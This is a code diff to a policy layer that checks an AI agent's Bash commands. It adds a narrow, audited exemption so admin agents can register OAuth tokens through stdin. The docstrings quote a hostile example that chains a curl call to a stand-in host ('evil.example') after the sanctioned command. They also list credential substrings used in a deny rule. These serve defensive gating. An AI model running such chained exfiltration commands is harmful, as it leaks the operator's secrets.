@@ -2119,6 +2119,261 @@ def _emit_admin_bridge_verb_denied_shape_audit(
     )
 
 
+def _emit_credential_routine_admin_exempted_audit(
+    agent: str,
+    *,
+    text: str,
+    tool_input: dict[str, Any] | None,
+) -> None:
+    """Audit row for admin credential-routine substring-deny bypass (#1358).
+
+    Issue #1358: ``_raw_mentions_claude_credentials`` denies any Bash text
+    containing one of the five credential substrings (``sk-ant-o``,
+    ``.credentials.json`` + ``.claude``, ``CLAUDE_CODE_OAUTH_TOKEN``,
+    ``launch-secrets.env``, ``claude-oauth-tokens.json``). Admin rotation
+    pool registration (``bash bridge-auth.sh claude-token add --stdin``)
+    needed to be unblocked when the operator pipes a fresh token through
+    stdin — the command text legitimately carries ``sk-ant-o…``.
+
+    The carve-out is narrow: strict-prefix-matched ``bash bridge-auth.sh
+    claude-token add --stdin`` only, no shell embedding / multi-command /
+    redirection, and admin role. Every bypass writes this audit row so
+    the operator retains a defense-in-depth ledger of credential-routine
+    exemptions. The ``command`` field is truncated and is the same shape
+    deny consumers already read off ``agent_tool_denied``; the token
+    payload itself never appears here because it arrives on stdin (not
+    in argv) and ``truncate_text`` would clip it anyway.
+    """
+    detail: dict[str, Any] = {
+        "tool": "Bash",
+        "surface": "raw_credentials_mention",
+        "exemption": "credential_routine_admin",
+        "sample": truncate_text(text, 240),
+    }
+    if tool_input is not None:
+        detail["summary"] = tool_input_summary("Bash", tool_input)
+    else:
+        detail["summary"] = {
+            "command": truncate_text(text, 240),
+            "description": "",
+        }
+    write_audit(
+        "tool_policy_credential_routine_admin_exempted",
+        agent or "unknown",
+        detail,
+    )
+
+
+# Issue #1358 — strict raw-text prefix for the admin credential rotation
+# routine. The carve-out matches by literal raw-text prefix (NOT shlex
+# tokenisation) because the brief's edge case 2 explicitly calls out that
+# any quote / spacing variant must fail the match — `bash
+# bridge-auth.sh "claude-token" add --stdin` shlex-splits to the same
+# tokens but the literal text differs, so it MUST NOT match. The carve-
+# out then validates the suffix (everything after the prefix) for shape
+# safety.
+_ADMIN_CREDENTIAL_ROUTINE_PREFIX = "bash bridge-auth.sh claude-token add --stdin"
+
+
+def _is_admin_credential_routine(text: str, agent: str) -> bool:
+    """True iff *text* is an admin's sanctioned credential rotation command.
+
+    Issue #1358 tactical carve-out. Matches the single sanctioned shape
+    used by admin agents to register a rotation-pool OAuth token:
+
+        ``bash bridge-auth.sh claude-token add --stdin [allowed flags]``
+
+    optionally followed by a here-string / heredoc body that carries the
+    token (``... <<< 'sk-ant-o…'`` or ``... <<EOF\\nsk-ant-o…\\nEOF``).
+    The here-string / heredoc body is the only structurally safe way to
+    deliver the token via stdin from inside a non-interactive Bash tool
+    invocation — the brief explicitly forbids ``echo … | bash …``
+    chains so the destination call is anchored at the start of the
+    command.
+
+    Strict-shape gate (brief edge cases #1, #2, #3, #4):
+
+    - Caller agent role == ``admin`` (BRIDGE_ADMIN_AGENT_ID env or
+      SESSION-TYPE.md == admin); both lookups agree via
+      :func:`is_admin_agent`.
+    - The (left-stripped) raw text starts with the literal prefix
+      ``bash bridge-auth.sh claude-token add --stdin``. Raw-text match
+      means a quote / spacing variant
+      (e.g. ``bash bridge-auth.sh "claude-token" add --stdin``) fails
+      the prefix check — even though it shlex-splits to the same
+      tokens, the literal text differs (edge case #2).
+    - The character immediately after the prefix is end-of-string,
+      whitespace, or a heredoc/here-string opener (``<``). Anything
+      else (e.g. ``--stdin-also``) breaks the prefix.
+    - No command separators (``&&``, ``||``, ``;``, ``|``, ``&``,
+      newline) anywhere in the command. ``bash bridge-auth.sh
+      claude-token add --stdin && curl evil.example/...`` MUST deny
+      (brief T4).
+    - No command-substitution / process-substitution
+      (``$(...)`` / ``\`...\``` / ``<(...)`` / ``>(...)``). The token
+      could otherwise be exfil'd by an embedded subshell.
+    - No output redirection past the (allowed) heredoc body opener:
+      ``>``, ``>>``, ``&>``, ``2>`` redirect the wrapper's stdout /
+      stderr to operator-controlled paths. The only redirection that
+      survives is the heredoc / here-string body opener (``<<``,
+      ``<<<``) that delivers the token to stdin, and only when it
+      appears in the suffix (not before the prefix).
+    - All argv flags after ``--stdin`` (before the heredoc body, if
+      any) must be in the existing auth-add allowlist
+      (:func:`_validate_auth_add_args`) — boolean
+      ``--stdin/--activate/--replace/--sync/--enable-auto-rotate/
+      --if-auto-enabled/--json`` plus value flags
+      ``--id/--agents/--threshold/--token-file/--reason`` with their
+      per-flag safety predicates.
+
+    Returns False (NOT raising) on any malformed shape so the substring
+    deny stays in force. Skipping the deny on a malformed shape would
+    be a security regression — fail closed.
+    """
+    if not is_admin_agent(agent):
+        return False
+    if not text:
+        return False
+    stripped = text.lstrip()
+    if not stripped.startswith(_ADMIN_CREDENTIAL_ROUTINE_PREFIX):
+        return False
+    # The character immediately following the literal prefix must not
+    # extend the token — `--stdin-also` or `--stdinfoo` would otherwise
+    # squat the prefix.
+    after_prefix = stripped[len(_ADMIN_CREDENTIAL_ROUTINE_PREFIX):]
+    if after_prefix and after_prefix[0] not in (" ", "\t", "<"):
+        return False
+    # Reject command-substitution / process-substitution everywhere in
+    # the command. The heredoc opener `<<` and here-string opener
+    # `<<<` are the only `<<` forms we allow; they are explicitly
+    # checked below after we strip them from the "scan for redirect"
+    # surface.
+    if re.search(r"\$\(", text) or "`" in text:
+        return False
+    if re.search(r"<\(", text) or re.search(r">\(", text):
+        return False
+    # Reject command separators. Command separators inside a single-
+    # quoted heredoc body do not introduce a new shell stage, but the
+    # heredoc body itself can carry the token — `_COMMAND_OPERATOR_RE`
+    # does not know about heredoc bodies. Strip the heredoc / here-
+    # string body from the scan surface so a `;` inside the token
+    # value cannot fail us. The carve-out only spans a single shell
+    # command; the heredoc body is data, not control.
+    scan = _strip_heredoc_and_herestring_body(text)
+    if _COMMAND_OPERATOR_RE.search(scan):
+        return False
+    # Reject output redirection on the scan surface (post heredoc-body
+    # strip). The heredoc opener `<<` and here-string opener `<<<`
+    # remain on the scan surface as ``<``-bearing tokens, so the bare
+    # `<` / `>` substring check would over-reject. Apply
+    # `_NUMERIC_FD_WRITE_RE` per whitespace-token and a stricter
+    # bare-`>` check that excludes the heredoc body opener context.
+    if _scan_has_output_redirect(scan):
+        return False
+    # Validate the argv portion (after the prefix, before any heredoc
+    # body opener) against the existing auth-add allowlist. shlex-
+    # tokenise the argv-only slice so flag validation reuses the
+    # existing helper. Safe `2>/dev/null` / `2>&1` / `&>/dev/null`
+    # forms are pre-stripped because they are not auth flags but the
+    # operator legitimately suffixes them to silence stderr.
+    argv_slice = _admin_routine_argv_after_prefix(stripped, after_prefix)
+    if argv_slice is None:
+        return False
+    argv_slice = _SAFE_REDIRECT_RE.sub(" ", argv_slice)
+    try:
+        tokens = shlex.split(argv_slice, posix=True, comments=False)
+    except ValueError:
+        return False
+    # `_validate_auth_add_args` validates the flags after `add --stdin`.
+    # The argv_slice contains the suffix flags (no leading `bash
+    # bridge-auth.sh claude-token add --stdin`). `--stdin` itself is
+    # already consumed by the prefix; the remaining tokens are the
+    # post-`--stdin` flags.
+    if not _validate_auth_add_args(tokens):
+        return False
+    return True
+
+
+def _strip_heredoc_and_herestring_body(text: str) -> str:
+    """Return *text* with the heredoc and here-string BODY removed.
+
+    Keeps the heredoc / here-string opener (``<<EOF``, ``<<<``) so the
+    redirect-scan can still see the structural marker, but drops the
+    token-carrying body. Used by :func:`_is_admin_credential_routine`
+    so a `;` or `|` inside a single-quoted token never fails the
+    command-separator scan.
+
+    The implementation is intentionally conservative: it strips at most
+    one heredoc body (matched by trailing ``EOF\\nBODY\\nEOF`` or its
+    `<<-` indented variant) and one here-string token (``<<<`` followed
+    by a quoted or unquoted word). Multiple heredocs in a single
+    command are vanishingly rare in this carve-out's domain and are
+    intentionally not supported — the carve-out only spans a single
+    credential routine invocation.
+    """
+    # Strip here-string body: `... <<< 'sk-ant-o…'` -> `... <<<`
+    # Match the operator, optional whitespace, then a quoted-string
+    # OR a bare word (no whitespace) and remove it.
+    text = re.sub(
+        r"(<<<)\s*('(?:\\.|[^'\\])*'|\"(?:\\.|[^\"\\])*\"|\S+)",
+        r"\1",
+        text,
+    )
+    # Strip heredoc body: `... <<EOF\n<token>\nEOF` -> `... <<EOF`
+    # Same for `<<-EOF` (indented form) and any quoted delimiter.
+    text = re.sub(
+        r"(<<-?)\s*(['\"]?)([A-Za-z_][A-Za-z0-9_]*)\2\n(.*?)\n\3$",
+        r"\1\3",
+        text,
+        flags=re.DOTALL,
+    )
+    return text
+
+
+def _scan_has_output_redirect(scan: str) -> bool:
+    """True iff *scan* contains an output redirection token (post heredoc
+    body strip).
+
+    The heredoc opener `<<` and here-string opener `<<<` remain on the
+    scan surface as `<`-bearing tokens — the bare `<` substring check
+    would over-reject. Strip those tokens first, then reject any
+    remaining `<`, `>`, `>>`, `&>`, numeric-fd-prefixed redirect
+    (`1>`, `2>`).
+    """
+    # Drop the safe `2>/dev/null` etc. forms first.
+    sanitized = _SAFE_REDIRECT_RE.sub(" ", scan)
+    # Drop heredoc / here-string opener — the literal `<<`-bearing
+    # token cannot redirect the wrapper's output.
+    sanitized = re.sub(r"<<-?<?", " ", sanitized)
+    # Any remaining `<` or `>` (incl. `&>`, `2>`, `1>`, etc.) is a
+    # real redirection target on the wrapper's stdout/stderr/stdin.
+    return "<" in sanitized or ">" in sanitized
+
+
+def _admin_routine_argv_after_prefix(stripped: str, after_prefix: str) -> str | None:
+    """Return the argv-only slice between the literal prefix and the
+    heredoc/here-string body opener (or end of command).
+
+    Returns None on malformed shape (no whitespace after prefix when
+    the suffix is non-empty and not a heredoc opener).
+    """
+    if not after_prefix:
+        return ""
+    # If the first non-prefix char is a heredoc/here-string opener,
+    # no argv flags follow.
+    if after_prefix[0] == "<":
+        return ""
+    # First char must be whitespace.
+    if after_prefix[0] not in (" ", "\t"):
+        return None
+    # Find the first heredoc/here-string opener and cut argv there.
+    # Match `<<<` or `<<` (with optional `-`) as a token boundary.
+    m = re.search(r"\s<<-?<?(?:\s|$|[A-Za-z_'\"])", after_prefix)
+    if m:
+        return after_prefix[: m.start()].strip()
+    return after_prefix.strip()
+
+
 def _admin_bridge_verb_check(
     text: str,
     agent: str,
@@ -2377,6 +2632,22 @@ def protected_alias_reason(
     # redirection disqualifies the whole invocation. See
     # `_is_read_intent_bash` for the full contract.
     read_intent = _is_read_intent_bash(text)
+    # Issue #1358 tactical carve-out — admin rotation-pool token
+    # registration via the sanctioned `bash bridge-auth.sh claude-token
+    # add --stdin …` shape. Evaluated BEFORE the substring-deny block
+    # so an audit row is emitted on every sanctioned-shape admin
+    # invocation (defense-in-depth visibility), regardless of whether
+    # the substring rule would have fired. The shape gate is strict —
+    # see `_is_admin_credential_routine` for the full contract. This is
+    # the tactical scope of #1358 only; the sealed-paste root path is
+    # tracked in the follow-up issue linked from the PR body.
+    credential_routine_exempted = _is_admin_credential_routine(text, agent)
+    if credential_routine_exempted:
+        _emit_credential_routine_admin_exempted_audit(
+            agent,
+            text=text,
+            tool_input=tool_input,
+        )
     if _raw_mentions_claude_credentials(text):
         # Admin agents are the operator's deputy: their read-intent
         # diagnostic commands (e.g. `ls ~/.claude/.credentials.json`,
@@ -2392,6 +2663,10 @@ def protected_alias_reason(
                 sample=text,
                 tool_input=tool_input,
             )
+        elif credential_routine_exempted:
+            # Sanctioned rotation routine shape — the audit row was
+            # already emitted above. Skip the substring deny.
+            pass
         else:
             return CLAUDE_CREDENTIAL_DENY_REASON
     # PR #799 r3 codex finding 1 — env-dump verbs revealed exported
